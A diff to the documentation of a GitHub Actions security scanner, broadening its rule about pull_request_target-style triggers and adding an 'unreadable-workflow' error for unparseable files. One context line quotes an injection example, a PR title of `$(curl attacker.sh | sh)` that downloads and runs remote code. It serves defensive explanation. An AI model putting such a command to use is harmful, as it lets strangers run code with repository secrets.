@@ -80,7 +80,7 @@ features:
     details: "An expression interpolated straight into a run: block is executed by the shell. A pull request title of `$(curl attacker.sh | sh)` is not a hypothetical — it is the most exploited pattern in GitHub Actions, and it is one grep away from being found."
   - title: "dangerous-pull-request-target"
     icon: "☢️"
-    details: "pull_request_target runs with the base repository's secrets. A job that then checks out the PR author's code hands those secrets to a stranger's script."
+    details: "pull_request_target, workflow_run and issue_comment run with the base repository's secrets. A job that then checks out the PR author's code, with actions/checkout, gh or git, hands those secrets to a stranger's script."
   - title: "excessive-permissions"
     icon: "🔓"
     details: "Flags write-all at workflow or job level, and workflows that declare no top-level permissions: at all — where the default is whatever the repository happens to be set to today."
@@ -104,6 +104,9 @@ buddy security --format github       # ::error annotations
 buddy security --ignore missing-timeout,unpinned-action
 buddy security path/to/repo
 ```
+
+A workflow file that cannot be parsed is reported as `unreadable-workflow`, at
+error severity: no rule could look at it, so it must not count as clean.
 
 On a GitHub runner the format defaults to `github`, so findings arrive as annotations on the offending lines without you configuring anything. It exits non-zero when a rule at error severity fires, which is what makes it a gate.
 
